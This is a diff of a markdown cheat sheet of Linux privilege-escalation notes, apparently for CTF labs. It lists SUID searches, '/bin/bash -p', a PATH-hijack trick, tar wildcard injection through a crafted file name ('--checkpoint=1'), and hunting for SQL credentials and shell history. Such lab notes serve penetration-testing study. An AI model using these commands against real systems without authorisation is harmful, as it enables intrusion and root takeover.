@@ -1,4 +1,4 @@
-# Awesome lab and cheatsheets
+# Awesome lab and cheat-sheets
 https://book.hacktricks.xyz/linux-unix/privilege-escalation
 
 https://tryhackme.com/room/linuxprivesc
@@ -10,9 +10,9 @@ checking users, architecture and services.
 ```
 history
 cat ~/.bash_history
-cat .viminfo # https://youtu.be/kbw4_4jUP_U?t=1915
-which gcc # https://github.com/mzet-/linux-exploit-suggester
-find . -type f -ls # under /home/user dir, finding all files
+cat .viminfo        # https://youtu.be/kbw4_4jUP_U?t=1915
+which gcc           # https://github.com/mzet-/linux-exploit-suggester
+find . -type f -ls  # under /home/user dir, finding all files
 ```
 
 # Git
@@ -24,21 +24,21 @@ find / -type d -name '.git' 2>/dev/null
 ```
 /opt
 /dev/shm
-/var/www/html # looking for sql credentials
-ls -alh /home/user -> .sth_customized
+/var/www/html      # looking for sql credentials
+ls -alh /home/user # looking for .sth_customized
 ```
 
 # Exploiting SUID Executable(bash, binaries)
 ### Search for SUID files and exploit
 * Search `find / -perm /4000 2>/dev/null` or  `find / -perm -u=s -type f 2>/dev/null`
+* Find all U&G `find / -type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null`
 * _**SUID3NUM! RUN IT BEFORE linpeas**_ https://github.com/Anon-Exploiter/SUID3NUM
 * Either gtfobins works or use `strings` or `ltrace`
-* Find all U&G `find / -type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null`
-* Find files owned by root `find / -user root 2>/dev/null`
+* Find files owned by lateralUser `find / -user lateralUser 2>/dev/null`
 * Exploit `ls -l /bin/bash` `/bin/bash -p`
 * `apt list --upgradable`
 * Worth to mention, try both with/without `sudo`. Like `nmap --interactive`
-### Missing part from the above lab. Environment variables
+### Missing part from the above lab. Environment variables after found an exploitable suid-binary
 ```
 user@debian:~$ echo "/bin/bash" > service
 user@debian:~$ chmod +x service 
@@ -55,7 +55,10 @@ or specific a user
 ```
 grep 'marcus' /etc -R 2>/dev/null
 ```
-or `groups`
+### Groups
+`groups` 
+
+https://wiki.debian.org/SystemGroups
 
 # Exploit tar wildcards
 https://www.helpnetsecurity.com/2014/06/27/exploiting-wildcards-on-linux/
@@ -67,13 +70,13 @@ touch /var/www/html/--checkpoint=1
 
 # Run as another user
 * `sudo -u user command` or `sudo -l`
-* `su -` instead of without the dash
+* `su -` better than without the dash
 * https://www.cyberciti.biz/open-source/command-line-hacks/linux-run-command-as-different-user/
 * https://www.oreilly.com/library/view/linux-security-cookbook/0596003919/ch05s03.html
 * https://unix.stackexchange.com/questions/7013/why-do-we-use-su-and-not-just-su
 
 # Cron is your friend 
-`cat /etc/crontab` `crontabs` `crontab -e` `crontab -l`
+`cat /etc/crontab` `crontabs` `crontab -l` `crontab -e` 
 or `ps -aux` `ps aux` for running process
 
 ### Watch out things like VNC 
